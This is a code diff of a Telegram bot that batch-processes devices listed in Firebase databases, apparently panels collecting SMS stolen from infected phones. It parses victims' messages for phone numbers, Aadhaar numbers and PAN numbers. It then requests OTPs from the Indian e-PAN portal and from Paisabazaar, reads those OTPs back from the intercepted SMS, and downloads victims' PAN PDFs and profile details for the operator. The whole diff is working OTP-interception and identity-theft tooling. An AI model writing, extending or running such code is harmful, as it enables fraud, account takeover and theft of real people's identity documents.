@@ -1027,7 +1027,7 @@ def handle_owner_command(chat_id, cmd_text):
 
     return False
 
-# ============== FIREBASE HELPERS (BATCH FIX) ==============
+# ============== FIREBASE HELPERS (NO SKIP ON <10 OR >10; MAX 10/BATCH) ==============
 def parse_firebase_links(text: str):
     found_links = []
     raw_parts = re.split(r'[\s,\n]+', text or "")
@@ -1132,112 +1132,86 @@ async def fetch_known_msg_keys(session: aiohttp.ClientSession, fb_url: str, cid:
         pass
     return set(fallback_keys or ())
 
-async def _get_fb_session():
-    return aiohttp.ClientSession(
-        timeout=aiohttp.ClientTimeout(total=OTP_TIMEOUT + 5),
-        headers={"User-Agent": "Mozilla/5.0"},
-    )
+async def collect_firebase_db_devices(
+    session: aiohttp.ClientSession,
+    fb_url: str,
+    seen_device_keys: set,
+    limit: int = 25,
+):
+    """Fetch all online devices and their recent messages in parallel for one Firebase DB."""
+    panel_name = fb_url.split('//')[1].split('.')[0] if '//' in fb_url else fb_url
+    db_short_id = panel_name[:8]
+    try:
+        async with session.get(f"{fb_url}clients.json", timeout=8) as r:
+            clients_data = await r.json() or {}
+    except Exception:
+        return [], {"online": 0, "with_msgs": 0, "with_phones": 0, "with_ids": 0}
 
-async def collect_next_firebase_batch(fb_urls, processed_cids: set, max_devices: int = MAX_BATCH_DEVICES):
-    """
-    Walk every Firebase DB in order, collect online devices that have not been
-    processed yet, and return up to max_devices of them. Mutates processed_cids.
-    """
-    batch = []
-    if not fb_urls:
-        return batch
+    if not isinstance(clients_data, dict):
+        return [], {"online": 0, "with_msgs": 0, "with_phones": 0, "with_ids": 0}
 
-    timeout = aiohttp.ClientTimeout(total=12)
-    async with aiohttp.ClientSession(timeout=timeout, headers={"User-Agent": "Mozilla/5.0"}) as session:
-        for fb_url in fb_urls:
-            if len(batch) >= max_devices:
-                break
+    online_targets = []
+    for cid, cdata in clients_data.items():
+        cid_str = str(cid)
+        device_key = f"{db_short_id}:{cid_str}"
+        if device_key in seen_device_keys:
+            continue
+        is_online = isinstance(cdata, dict) and (
+            cdata.get("status") is True or str(cdata.get("status")).lower() == "true"
+        )
+        if is_online:
+            online_targets.append((cid_str, cdata, device_key))
 
-            panel_name = fb_url.split("//")[1].split(".")[0] if "//" in fb_url else fb_url
-            db_short_id = panel_name[:8]
+    fetch_sem = asyncio.Semaphore(30)
 
+    async def _fetch_one(cid_str: str, cdata: dict, device_key: str):
+        async with fetch_sem:
+            msgs = {}
+            known_keys = set()
             try:
-                async with session.get(f"{fb_url}clients.json") as r:
-                    clients_data = await r.json(content_type=None) or {}
+                async with session.get(f'{fb_url}messages/{cid_str}.json?orderBy="$key"&limitToLast={limit}', timeout=6) as m_req:
+                    m_data = await m_req.json()
+                    if isinstance(m_data, dict):
+                        msgs = m_data
+                        known_keys = set(m_data.keys())
             except Exception:
-                continue
+                return None
 
-            if not isinstance(clients_data, dict):
-                continue
+            phones = extract_phones_from_messages(msgs)
+            pans = extract_pan_candidates_from_messages(msgs)
+            tag = extract_device_tag(cdata, msgs, cid_str)
+            blob = json.dumps({"cid": cid_str, "tag": tag, "phones": phones, "msgs": msgs})
+            twelve_digit_ids = list(dict.fromkeys(re.findall(r"(?<!\d)(\d{12})(?!\d)", blob)))
+            ack_match = re.search(r"\b(FOS[A-Z0-9]+)\b", blob, re.IGNORECASE)
+            ack_num = ack_match.group(1).upper() if ack_match else ""
 
-            online_targets = []
-            for cid, cdata in clients_data.items():
-                cid_str = str(cid)
-                device_key = f"{db_short_id}:{cid_str}"
-                if device_key in processed_cids or cid_str in processed_cids:
-                    continue
-                is_online = isinstance(cdata, dict) and (
-                    cdata.get("status") is True
-                    or str(cdata.get("status")).lower() == "true"
-                )
-                if is_online:
-                    online_targets.append((cid_str, cdata, device_key))
+            return {
+                "device_key": device_key,
+                "firebase_url": fb_url,
+                "panel": panel_name,
+                "db_short_id": db_short_id,
+                "cid": cid_str,
+                "tag": tag,
+                "msgs": msgs,
+                "phones": phones,
+                "pans": pans,
+                "twelve_digit_ids": twelve_digit_ids,
+                "ack_num": ack_num,
+                "known_keys": known_keys,
+            }
 
-            if not online_targets:
-                continue
-
-            remaining = max_devices - len(batch)
-            fetch_sem = asyncio.Semaphore(30)
-
-            async def _fetch_one(cid_str, cdata, device_key):
-                async with fetch_sem:
-                    msgs = {}
-                    known_keys = set()
-                    try:
-                        async with session.get(
-                            f'{fb_url}messages/{cid_str}.json?orderBy="$key"&limitToLast=25'
-                        ) as m_req:
-                            m_data = await m_req.json(content_type=None)
-                            if isinstance(m_data, dict):
-                                msgs = m_data
-                                known_keys = set(m_data.keys())
-                    except Exception:
-                        return None
-
-                    phones = extract_phones_from_messages(msgs)
-                    pans = extract_pan_candidates_from_messages(msgs)
-                    tag = extract_device_tag(cdata, msgs, cid_str)
-                    blob = json.dumps({"cid": cid_str, "tag": tag, "phones": phones, "msgs": msgs})
-                    twelve_digit_ids = list(dict.fromkeys(re.findall(r"(?<!\d)(\d{12})(?!\d)", blob)))
-                    ack_match = re.search(r"\b(FOS[A-Z0-9]+)\b", blob, re.IGNORECASE)
-                    ack_num = ack_match.group(1).upper() if ack_match else ""
-
-                    return {
-                        "device_key": device_key,
-                        "firebase_url": fb_url,
-                        "panel": panel_name,
-                        "db_short_id": db_short_id,
-                        "cid": cid_str,
-                        "tag": tag,
-                        "msgs": msgs,
-                        "phones": phones,
-                        "pans": pans,
-                        "twelve_digit_ids": twelve_digit_ids,
-                        "ack_num": ack_num,
-                        "known_keys": known_keys,
-                    }
-
-            fetched = await asyncio.gather(
-                *(_fetch_one(*t) for t in online_targets[:remaining])
-            )
-            for dev in fetched:
-                if dev is None:
-                    continue
-                if len(batch) >= max_devices:
-                    break
-                batch.append(dev)
-                processed_cids.add(dev["device_key"])
-                processed_cids.add(dev["cid"])
-
-    return batch
+    fetched = await asyncio.gather(*(_fetch_one(*t) for t in online_targets))
+    devices = [d for d in fetched if d is not None]
+    stats = {
+        "online": len(online_targets),
+        "with_msgs": sum(1 for d in devices if d["msgs"]),
+        "with_phones": sum(1 for d in devices if d["phones"]),
+        "with_ids": sum(1 for d in devices if d["twelve_digit_ids"]),
+    }
+    return devices, stats
 
 async def wait_for_device_otp_30s(
-    session,
+    session: aiohttp.ClientSession,
     fb_url: str,
     cid: str,
     known_keys: set,
@@ -1255,10 +1229,8 @@ async def wait_for_device_otp_30s(
         if stop_check and stop_check():
             return None
         try:
-            async with session.get(
-                f'{fb_url}messages/{cid}.json?orderBy="$key"&limitToLast=15'
-            ) as r:
-                msgs = await r.json(content_type=None)
+            async with session.get(f'{fb_url}messages/{cid}.json?orderBy="$key"&limitToLast=15', timeout=5) as r:
+                msgs = await r.json()
                 otp_found = extract_otp_from_messages(msgs, known_keys=known_keys)
                 if otp_found:
                     return otp_found
@@ -1619,23 +1591,21 @@ def download_epan_pdf_with_session(sess, ack_num: str, id_digits: str, pan: str 
 def obtain_device_details_and_id(dev: dict):
     msgs = dev.get("msgs") or {}
     phones = dev.get("phones") or []
+    twelve_digit_ids = dev.get("twelve_digit_ids")
+    ack_num = dev.get("ack_num") or ""
     blob = json.dumps({"cid": dev.get("cid"), "tag": dev.get("tag"), "phones": phones, "msgs": msgs})
 
-    twelve_digit_ids = []
-    seen = set()
-    for m_val in re.findall(r"(?<!\d)(\d{12})(?!\d)", blob):
-        if m_val not in seen:
-            seen.add(m_val)
-            twelve_digit_ids.append(m_val)
-
-    ack_match = re.search(r"\b(FOS[A-Z0-9]+)\b", blob, re.IGNORECASE)
-    ack_num = ack_match.group(1).upper() if ack_match else ""
+    if twelve_digit_ids is None:
+        twelve_digit_ids = list(dict.fromkeys(re.findall(r"(?<!\d)(\d{12})(?!\d)", blob)))
+    if not ack_num:
+        ack_match = re.search(r"\b(FOS[A-Z0-9]+)\b", blob, re.IGNORECASE)
+        ack_num = ack_match.group(1).upper() if ack_match else ""
 
     name_match = re.search(r"(?:name|holder|customer)\s*[:=-]\s*([A-Za-z][A-Za-z .]{1,30})", blob, re.IGNORECASE)
     extracted_name = name_match.group(1).strip().upper() if name_match else ""
 
     if not twelve_digit_ids:
-        return False, "EID OTP timeout (No SMS arrived)"
+        return False, "No 12-digit ID in SMS"
 
     return True, {
         "id_number": twelve_digit_ids[0],
@@ -1645,7 +1615,8 @@ def obtain_device_details_and_id(dev: dict):
         "phone": phones[0] if phones else "",
     }
 
-def execute_pan_pdf_after_details_and_otp(id_number: str, ack_num: str, otp_code: str, include_adhar_pdf: bool = False):
+def initiate_epan_otp_for_device(id_number: str):
+    """Step 1 & 2: Check e-PAN request and trigger Aadhaar OTP via validateOTP in a live session."""
     digits = re.sub(r"\D", "", id_number or "")
     if len(digits) != 12:
         return False, "Invalid 12-digit ID"
@@ -1656,37 +1627,149 @@ def execute_pan_pdf_after_details_and_otp(id_number: str, ack_num: str, otp_code
         api_headers = _epan_base_headers()
         api_headers["Content-Type"] = "application/json"
 
-        details = {}
-        entity_resp = sess.post(
+        check_resp = sess.post(
             EPAN_GET_ENTITY_URL,
             headers=api_headers,
             json={
                 "serviceName": "ePanDetlService",
                 "aadhaarNum": digits,
-                "uidaiDetailsFlag": "Y",
+                "uidaiDetailsFlag": "N",
                 "viewPanStatusFlag": "Y",
-                "otp": str(otp_code).strip(),
             },
             timeout=15,
         )
-        if entity_resp.status_code == 200:
-            try:
-                parsed = entity_resp.json()
-                if isinstance(parsed, dict):
-                    details = parsed
-                elif isinstance(parsed, list) and parsed and isinstance(parsed[0], dict):
-                    code = str(parsed[0].get("code") or "").strip()
-                    if code and code != "EF00000":
-                        return False, _extract_epan_error_message(parsed, f"Portal {code}")
-            except Exception:
-                pass
+        if check_resp.status_code != 200:
+            _close_epan_session(sess)
+            return False, f"Check HTTP {check_resp.status_code}"
 
-        resolved_ack = (ack_num or str(details.get("ackNum") or "")).strip()
-        if not resolved_ack:
-            return False, _extract_epan_error_message(details, "Missing ACK ID")
+        try:
+            check_data = check_resp.json()
+        except Exception:
+            check_data = None
+        if isinstance(check_data, list) and check_data:
+            code = str(check_data[0].get("code") or "").strip()
+            if code and code != "EF00000":
+                msg = _extract_epan_error_message(check_data, f"Portal {code}")
+                _close_epan_session(sess)
+                return False, msg[:36]
 
+        otp_resp = sess.post(
+            EPAN_VALIDATE_OTP_URL,
+            headers=api_headers,
+            json={
+                "serviceName": "ePanDetlService",
+                "aadhaarNum": digits,
+                "uidaiDetailsFlag": "N",
+                "viewPanStatusFlag": "Y",
+                "emailValidationReq": "N",
+            },
+            timeout=20,
+        )
+        if otp_resp.status_code != 200:
+            _close_epan_session(sess)
+            return False, f"OTP Send HTTP {otp_resp.status_code}"
+
+        try:
+            otp_data = otp_resp.json()
+        except Exception:
+            otp_data = {}
+
+        msgs = otp_data.get("messages") or []
+        msg_code = str(msgs[0].get("code") or "") if msgs and isinstance(msgs[0], dict) else ""
+        if msg_code and msg_code != "EF00000":
+            err = _extract_epan_error_message(otp_data, f"OTP {msg_code}")
+            _close_epan_session(sess)
+            return False, err[:36]
+
+        txn_no = str(otp_data.get("txnNo") or "").strip()
+        if not txn_no:
+            err = _extract_epan_error_message(otp_data, "Missing txnNo")
+            _close_epan_session(sess)
+            return False, err[:36]
+
+        return True, {"session": sess, "aadhaar": digits, "txn_no": txn_no}
+    except Exception as e:
+        _close_epan_session(sess)
+        return False, str(e)[:36]
+
+def verify_epan_with_session(
+    sess,
+    id_number: str,
+    txn_no: str,
+    otp_code: str,
+    ack_num: str = "",
+    download_pdf: bool = True,
+    include_adhar_pdf: bool = False,
+):
+    """Step 3, 4 & 5: Verify OTP with txnNo in the same session, then download e-PAN PDF."""
+    digits = re.sub(r"\D", "", id_number or "")
+    otp_clean = re.sub(r"\D", "", otp_code or "")
+    if len(digits) != 12:
+        return False, "Invalid 12-digit ID"
+    if len(otp_clean) < 4:
+        return False, "Invalid OTP"
+
+    try:
+        api_headers = _epan_base_headers()
+        api_headers["Content-Type"] = "application/json"
+
+        verify_payload = {
+            "serviceName": "ePanDetlService",
+            "aadhaarNum": digits,
+            "uidaiDetailsFlag": "Y",
+            "viewPanStatusFlag": "Y",
+            "otp": otp_clean,
+        }
+        if txn_no:
+            verify_payload["txnNo"] = txn_no
+
+        entity_resp = sess.post(
+            EPAN_GET_ENTITY_URL,
+            headers=api_headers,
+            json=verify_payload,
+            timeout=20,
+        )
+        if entity_resp.status_code != 200:
+            return False, f"Verify HTTP {entity_resp.status_code}"
+
+        try:
+            details = entity_resp.json()
+        except Exception:
+            return False, "Invalid verify response"
+
+        if isinstance(details, list):
+            return False, _extract_epan_error_message(details, "OTP verify failed")[:36]
+
+        errors = details.get("errors") or []
+        msgs = details.get("messages") or []
+        msg_code = str(msgs[0].get("code") or "") if msgs and isinstance(msgs[0], dict) else ""
+        if errors or (msg_code and msg_code != "EF00000"):
+            return False, _extract_epan_error_message(details, "OTP rejected")[:36]
+
+        resolved_ack = (str(details.get("ackNum") or "") or ack_num).strip()
         pan_no = str(details.get("pan") or "").strip()
         holder_name = str(details.get("aadhaarName") or "").strip().upper()
+        dob = str(details.get("aadhaarBirthDt") or "").strip()
+        is_pdf_gen = str(details.get("isPdfGenerated") or "").strip().upper()
+        remarks = str(details.get("remarksTxt") or "").strip()
+
+        if not download_pdf:
+            if not (pan_no or resolved_ack):
+                return False, (remarks or "No PAN details")[:36]
+            return True, {
+                "details": details,
+                "ack_num": resolved_ack,
+                "pan": pan_no,
+                "name": holder_name,
+                "dob": dob,
+                "remarks": remarks,
+            }
+
+        if not resolved_ack:
+            return False, (remarks or _extract_epan_error_message(details, "Missing ACK ID"))[:36]
+        if is_pdf_gen == "N":
+            return False, (remarks or "PDF not generated yet")[:36]
+
         ok, pdf_res = download_epan_pdf_with_session(sess, resolved_ack, digits, pan=pan_no)
         if not ok:
             return False, pdf_res
@@ -1699,6 +1782,8 @@ def execute_pan_pdf_after_details_and_otp(id_number: str, ack_num: str, otp_code
             "ack_num": resolved_ack,
             "pan": pan_no,
             "name": holder_name,
+            "dob": dob,
+            "remarks": remarks,
         }
 
         if include_adhar_pdf:
@@ -1712,8 +1797,6 @@ def execute_pan_pdf_after_details_and_otp(id_number: str, ack_num: str, otp_code
         return True, result
     except Exception as e:
         return False, str(e)[:36]
-    finally:
-        _close_epan_session(sess)
 
 def process_adhar_to_pan_pdf(input_value: str):
     raw = (input_value or "").strip()
@@ -1733,242 +1816,514 @@ def process_adhar_to_pan_pdf(input_value: str):
     finally:
         _close_epan_session(sess)
 
-def _format_two_col_board(panel_name: str, done_count: int, total_count: int, ok_count: int, fail_count: int, row_pairs: list):
-    col1_w = 24
-    header = f"{'DEVICE / MOBILE':<{col1_w}} | {'STATUS'}"
-    sep = "-" * (col1_w + 34)
-    if row_pairs:
-        lines = []
-        for left_txt, right_txt in row_pairs:
-            c1 = html.escape(left_txt[:col1_w]).ljust(col1_w)
-            lines.append(f"{c1} | {html.escape(right_txt)}")
-        table_body = "\n".join(lines)
-    else:
-        table_body = "Scanning available devices... | ⏳ Running"
+class FirebaseBatchBoard:
+    def __init__(self, chat_id: int, message_id: int):
+        self.chat_id = chat_id
+        self.message_id = message_id
+        self.last_update = 0.0
+        self.last_text = ""
 
-    return (
-        f"⚡ <b>FIREBASE AUTO BATCH DOWNLOAD</b>\n\n"
-        f"💎 <b>Panel:</b> <code>{html.escape(panel_name)}</code>\n"
-        f"📊 <b>Progress:</b> {done_count}/{total_count} (🟢 {ok_count} | 🔴 {fail_count})\n\n"
-        f"<pre>{header}\n{sep}\n{table_body}</pre>"
-    )
+    def _build_board(self, panel_name: str, batch_num: int, total_done: int, ok_total: int, fail_total: int, slots: list):
+        col1_w = 24
+        header = f"{'DEVICE / MOBILE':<{col1_w}} | {'STATUS'}"
+        sep = "-" * (col1_w + 30)
+        done_in_batch = sum(1 for s in slots if s["done"])
+        ok_in_batch = sum(1 for s in slots if s["ok"])
+        fail_in_batch = sum(1 for s in slots if s["done"] and not s["ok"])
+
+        rows = []
+        for s in slots:
+            c1 = html.escape(s["col_left"][:col1_w]).ljust(col1_w)
+            rows.append(f"{c1} | {html.escape(s['status'][:38])}")
+        table_body = "\n".join(rows) if rows else "Scanning available devices... | ⏳ Running"
+
+        return (
+            f"⚡ <b>FIREBASE AUTO BATCH (BATCH #{batch_num})</b>\n\n"
+            f"💎 <b>Panel:</b> <code>{html.escape(panel_name)}</code>\n"
+            f"📊 <b>Batch:</b> {done_in_batch}/{len(slots)} (🟢 {ok_in_batch} | 🔴 {fail_in_batch}) • "
+            f"<b>Total:</b> {total_done} (🟢 {ok_total} | 🔴 {fail_total})\n\n"
+            f"<pre>{header}\n{sep}\n{table_body}</pre>"
+        )
+
+    async def render(
+        self,
+        panel_name: str,
+        batch_num: int,
+        total_done: int,
+        ok_total: int,
+        fail_total: int,
+        slots: list,
+        force: bool = False,
+        reply_markup=None,
+    ):
+        now = time.monotonic()
+        if not force and (now - self.last_update < 1.0):
+            return
+        board = self._build_board(panel_name, batch_num, total_done, ok_total, fail_total, slots)
+        if len(board) > 3950:
+            board = board[:3950] + "\n<i>...truncated</i>"
+        if board == self.last_text and not force:
+            return
+        res = await asyncio.to_thread(
+            safe_edit_message,
+            self.chat_id,
+            self.message_id,
+            board,
+            reply_markup if reply_markup is not None else get_cancel_keyboard(),
+        )
+        if res is not None:
+            self.last_update = time.monotonic()
+            self.last_text = board
 
 def run_firebase_batch_workflow(chat_id: int, status_mid: int, mode: str, fb_urls: list):
     """
     Runs unlimited batches of up to MAX_BATCH_DEVICES (10) devices per batch.
-    Never skips batches with fewer than 10 devices and renders a 2-column table.
+    Never skips batches with fewer than 10 devices and switches Firebase DBs automatically.
     """
+    def _is_stopped():
+        return get_session(chat_id).get("step") != "running_firebase_batch"
+
     async def _runner():
-        processed_cids = set()
+        seen_device_keys = set()
         batch_num = 0
         total_devices_processed = 0
         total_pdfs_sent = 0
-        all_pairs = []
         ok_total = 0
         fail_total = 0
         last_panel = "firebase"
-        board_lock = asyncio.Lock()
+        completed_summaries = []
+        agg_stats = {"online": 0, "with_msgs": 0, "with_phones": 0, "with_ids": 0}
+        board = FirebaseBatchBoard(chat_id, status_mid)
+        browser_sem = asyncio.Semaphore(2)
+        fb_index = 0
+        db_queue = []
 
-        otp_session = await _get_fb_session()
+        connector = aiohttp.TCPConnector(limit=50)
+        async with aiohttp.ClientSession(connector=connector) as http_session:
+            while not _is_stopped():
+                batch_devices = []
 
-        try:
-            while True:
-                cur_sess = get_session(chat_id)
-                if cur_sess.get("step") != "running_firebase_batch":
-                    break
+                while len(batch_devices) < MAX_BATCH_DEVICES and not _is_stopped():
+                    if not db_queue:
+                        if fb_index >= len(fb_urls):
+                            break
+                        active_fb = fb_urls[fb_index]
+                        cur_panel = active_fb.split('//')[1].split('.')[0] if '//' in active_fb else active_fb
+                        await asyncio.to_thread(
+                            safe_edit_message,
+                            chat_id,
+                            status_mid,
+                            f"🔄 <b>Scanning Firebase DB ({fb_index + 1}/{len(fb_urls)}):</b> <code>{html.escape(cur_panel)}</code>...",
+                            get_cancel_keyboard(),
+                        )
+                        fetched_devs, db_stats = await collect_firebase_db_devices(
+                            http_session,
+                            active_fb,
+                            seen_device_keys=seen_device_keys,
+                            limit=25,
+                        )
+                        for k in agg_stats:
+                            agg_stats[k] += db_stats.get(k, 0)
 
-                batch_devices = await collect_next_firebase_batch(
-                    fb_urls,
-                    processed_cids=processed_cids,
-                    max_devices=MAX_BATCH_DEVICES,
-                )
+                        # Filter devices suitable for the selected mode and avoid duplicates
+                        for dev in fetched_devs:
+                            if dev["device_key"] in seen_device_keys:
+                                continue
+                            if mode == "fb_to_adhar" and (dev["phones"] or dev["twelve_digit_ids"]):
+                                db_queue.append(dev)
+                            elif mode == "fb_to_pan_details" and (dev["twelve_digit_ids"] or dev["phones"] or dev["pans"]):
+                                db_queue.append(dev)
+                            elif mode in ("fb_to_pan_pdfs", "fb_to_adhar_pan_pdfs") and dev["twelve_digit_ids"]:
+                                db_queue.append(dev)
+
+                        fb_index += 1
+                        if not db_queue:
+                            continue
+
+                    while db_queue and len(batch_devices) < MAX_BATCH_DEVICES:
+                        cand = db_queue.pop(0)
+                        if cand["device_key"] in seen_device_keys:
+                            continue
+                        seen_device_keys.add(cand["device_key"])
+                        batch_devices.append(cand)
+
+                    # Keep each batch scoped to one panel when possible before switching DBs
+                    if batch_devices:
+                        break
+
                 if not batch_devices:
                     break
 
                 batch_num += 1
                 last_panel = batch_devices[0]["panel"]
                 batch_start_idx = total_devices_processed + 1
-                batch_total_planned = batch_start_idx + len(batch_devices) - 1
-                done_in_batch = 0
-
-                async def _refresh_board():
-                    async with board_lock:
-                        cur_done = total_devices_processed + done_in_batch
-                        edit_message(
-                            chat_id,
-                            status_mid,
-                            _format_two_col_board(
-                                last_panel,
-                                cur_done,
-                                batch_total_planned,
-                                ok_total,
-                                fail_total,
-                                all_pairs,
-                            ),
-                        )
-
-                await _refresh_board()
-
-                async def _handle_one_device(pos: int, dev: dict):
-                    nonlocal total_pdfs_sent, ok_total, fail_total, done_in_batch
+                slots = []
+                for pos, dev in enumerate(batch_devices, start=1):
                     global_idx = batch_start_idx + pos - 1
                     cid = dev["cid"]
                     phones = dev["phones"]
-                    pans = dev["pans"]
                     suffix_id = phones[0][-4:] if phones else cid[-4:]
                     tag = dev.get("tag") or f"@{cid[:8].upper()}"
-                    col_left = f"[{global_idx:02d}] …{suffix_id} ({tag})"
+                    slots.append({
+                        "dev": dev,
+                        "col_left": f"[{global_idx:02d}] …{suffix_id} ({tag})",
+                        "status": "⏳ Queued...",
+                        "done": False,
+                        "ok": False,
+                    })
+
+                state_lock = asyncio.Lock()
+
+                async def _render_cur(force: bool = False):
+                    async with state_lock:
+                        cur_done = total_devices_processed + sum(1 for s in slots if s["done"])
+                    await board.render(last_panel, batch_num, cur_done, ok_total, fail_total, slots, force=force)
+
+                await _render_cur(force=True)
+
+                async def _handle_slot(slot: dict):
+                    nonlocal total_pdfs_sent, ok_total, fail_total
+                    dev = slot["dev"]
+                    cid = dev["cid"]
+                    fb_url = dev["firebase_url"]
+                    phones = dev["phones"]
+                    pans = dev["pans"]
+
+                    if _is_stopped():
+                        slot["status"] = "⏹️ Cancelled"
+                        slot["done"] = True
+                        return
 
                     if mode == "fb_to_adhar":
-                        async with board_lock:
-                            if phones:
+                        parts = []
+                        if phones:
+                            parts.append(", ".join(phones[:2]))
+                        if dev["twelve_digit_ids"]:
+                            parts.append(dev["twelve_digit_ids"][0])
+                        async with state_lock:
+                            if parts:
                                 ok_total += 1
-                                all_pairs.append((col_left, f"🟢 {', '.join(phones[:2])}"))
+                                slot["ok"] = True
+                                slot["status"] = f"🟢 {' | '.join(parts)}"
+                                completed_summaries.append(f"{slot['col_left']} → {' | '.join(parts)}")
                             else:
                                 fail_total += 1
-                                all_pairs.append((col_left, "❌ Download OTP timeout (No SMS arrived)"))
-                            done_in_batch += 1
-                        await _refresh_board()
+                                slot["status"] = "❌ No phone/ID in SMS"
+                            slot["done"] = True
+                        await _render_cur()
                         return
 
                     if mode == "fb_to_pan_details":
-                        otp_val = await wait_for_device_otp_30s(
-                            otp_session,
-                            dev["firebase_url"],
-                            cid,
-                            known_keys=dev.get("known_keys"),
-                            timeout_sec=OTP_TIMEOUT,
-                        )
-                        async with board_lock:
-                            if pans:
+                        # Priority 1: If PAN already present in SMS, report directly
+                        if pans and not dev["twelve_digit_ids"]:
+                            async with state_lock:
                                 ok_total += 1
-                                all_pairs.append((col_left, f"🟢 Done ({pans[0]})"))
-                            elif otp_val:
-                                ok_total += 1
-                                all_pairs.append((col_left, f"🟢 OTP {otp_val}"))
-                            else:
-                                fail_total += 1
-                                all_pairs.append((col_left, "❌ Download OTP timeout (No SMS arrived)"))
-                            done_in_batch += 1
-                        await _refresh_board()
+                                slot["ok"] = True
+                                slot["status"] = f"🟢 PAN: {pans[0]}"
+                                slot["done"] = True
+                                completed_summaries.append(f"{slot['col_left']} → PAN: {pans[0]}")
+                            await _render_cur()
+                            return
+
+                        # Priority 2: 12-digit Aadhaar present -> e-Portal OTP -> PAN details
+                        if dev["twelve_digit_ids"]:
+                            aadhaar_id = dev["twelve_digit_ids"][0]
+                            slot["status"] = "📡 Sending e-Portal OTP..."
+                            await _render_cur()
+                            known_keys = await fetch_known_msg_keys(http_session, fb_url, cid, dev.get("known_keys"))
+                            ok_init, init_res = await asyncio.to_thread(initiate_epan_otp_for_device, aadhaar_id)
+                            if not ok_init:
+                                async with state_lock:
+                                    fail_total += 1
+                                    slot["status"] = f"❌ {init_res}"
+                                    slot["done"] = True
+                                await _render_cur()
+                                return
+
+                            epan_sess = init_res["session"]
+                            txn_no = init_res["txn_no"]
+                            try:
+                                slot["status"] = f"⏳ Waiting OTP ({OTP_TIMEOUT}s)..."
+                                await _render_cur()
+                                otp_val = await wait_for_device_otp_30s(
+                                    http_session, fb_url, cid, known_keys, timeout_sec=OTP_TIMEOUT, stop_check=_is_stopped
+                                )
+                                if not otp_val:
+                                    async with state_lock:
+                                        fail_total += 1
+                                        slot["status"] = "❌ OTP timeout (No SMS)"
+                                        slot["done"] = True
+                                    await _render_cur()
+                                    return
+
+                                slot["status"] = f"🔑 Verifying OTP {otp_val}..."
+                                await _render_cur()
+                                ok_ver, ver_res = await asyncio.to_thread(
+                                    verify_epan_with_session, epan_sess, aadhaar_id, txn_no, otp_val, dev.get("ack_num", ""), False, False
+                                )
+                            finally:
+                                _close_epan_session(epan_sess)
+
+                            async with state_lock:
+                                if ok_ver:
+                                    ok_total += 1
+                                    slot["ok"] = True
+                                    pan_txt = ver_res.get("pan") or ver_res.get("ack_num") or "OK"
+                                    nm_txt = ver_res.get("name") or ""
+                                    slot["status"] = f"🟢 {pan_txt} ({nm_txt[:16]})" if nm_txt else f"🟢 {pan_txt}"
+                                    completed_summaries.append(f"{slot['col_left']} → PAN: {pan_txt} | {nm_txt}")
+                                else:
+                                    fail_total += 1
+                                    slot["status"] = f"❌ {ver_res}"
+                                slot["done"] = True
+                            await _render_cur()
+                            return
+
+                        # Priority 3: 10-digit phone -> Paisabazaar OTP -> PAN profile
+                        if phones:
+                            phone10 = phones[0]
+                            async with browser_sem:
+                                slot["status"] = "🌐 Sending PB OTP..."
+                                await _render_cur()
+                                known_keys = await fetch_known_msg_keys(http_session, fb_url, cid, dev.get("known_keys"))
+                                driver = None
+                                try:
+                                    driver = await asyncio.to_thread(get_driver)
+                                    ok_pb, pb_msg = await asyncio.to_thread(initiate_paisabazaar_login, driver, phone10)
+                                    if not ok_pb:
+                                        async with state_lock:
+                                            fail_total += 1
+                                            slot["status"] = f"❌ {str(pb_msg)[:30]}"
+                                            slot["done"] = True
+                                        await _render_cur()
+                                        return
+
+                                    slot["status"] = f"⏳ Waiting PB OTP ({OTP_TIMEOUT}s)..."
+                                    await _render_cur()
+                                    otp_val = await wait_for_device_otp_30s(
+                                        http_session, fb_url, cid, known_keys, timeout_sec=OTP_TIMEOUT, stop_check=_is_stopped
+                                    )
+                                    if not otp_val:
+                                        async with state_lock:
+                                            fail_total += 1
+                                            slot["status"] = "❌ PB OTP timeout"
+                                            slot["done"] = True
+                                        await _render_cur()
+                                        return
+
+                                    slot["status"] = f"🔑 Extracting ({otp_val})..."
+                                    await _render_cur()
+                                    ok_ext, ext_res = await asyncio.to_thread(submit_paisabazaar_otp_and_extract, driver, otp_val)
+                                    async with state_lock:
+                                        if ok_ext:
+                                            ok_total += 1
+                                            slot["ok"] = True
+                                            pan_card = ext_res.get("panCard") or "N/A"
+                                            full_nm = f"{ext_res.get('firstName', '')} {ext_res.get('lastName', '')}".strip()
+                                            slot["status"] = f"🟢 {pan_card} ({full_nm[:14]})"
+                                            completed_summaries.append(f"{slot['col_left']} → {pan_card} | {full_nm} | {phone10}")
+                                        else:
+                                            fail_total += 1
+                                            slot["status"] = "❌ No PB profile data"
+                                        slot["done"] = True
+                                    await _render_cur()
+                                except Exception as ex:
+                                    async with state_lock:
+                                        fail_total += 1
+                                        slot["status"] = f"❌ {str(ex)[:30]}"
+                                        slot["done"] = True
+                                    await _render_cur()
+                                finally:
+                                    if driver:
+                                        try:
+                                            await asyncio.to_thread(driver.quit)
+                                        except Exception:
+                                            pass
+                            return
+
+                        async with state_lock:
+                            fail_total += 1
+                            slot["status"] = "❌ No phone/ID in SMS"
+                            slot["done"] = True
+                        await _render_cur()
                         return
 
+                    # Modes: fb_to_pan_pdfs / fb_to_adhar_pan_pdfs
                     det_ok, det_res = obtain_device_details_and_id(dev)
                     if not det_ok:
-                        async with board_lock:
+                        async with state_lock:
                             fail_total += 1
-                            all_pairs.append((col_left, f"❌ {det_res}"))
-                            done_in_batch += 1
-                        await _refresh_board()
+                            slot["status"] = f"❌ {det_res}"
+                            slot["done"] = True
+                        await _render_cur()
                         return
 
-                    otp_val = await wait_for_device_otp_30s(
-                        otp_session,
-                        dev["firebase_url"],
-                        cid,
-                        known_keys=dev.get("known_keys"),
-                        timeout_sec=OTP_TIMEOUT,
-                    )
-                    if not otp_val:
-                        async with board_lock:
+                    aadhaar_id = det_res["id_number"]
+                    ack_hint = det_res.get("ack_num", "")
+
+                    # If both ACK (FOS...) and 12-digit ID are already in SMS, try direct PDF download first
+                    if ack_hint:
+                        slot["status"] = f"📄 Downloading ({ack_hint[:10]})..."
+                        await _render_cur()
+                        ok_dir, dir_res = await asyncio.to_thread(process_adhar_to_pan_pdf, f"{ack_hint} {aadhaar_id}")
+                        if ok_dir:
+                            pan_fname, pan_bytes = dir_res
+                            await asyncio.to_thread(
+                                send_document,
+                                chat_id,
+                                pan_bytes,
+                                pan_fname,
+                                f"📄 <b>PAN PDF</b> — <code>{html.escape(pan_fname)}</code> (Batch #{batch_num}, Device: <code>{html.escape(cid[:12])}</code>)",
+                            )
+                            async with state_lock:
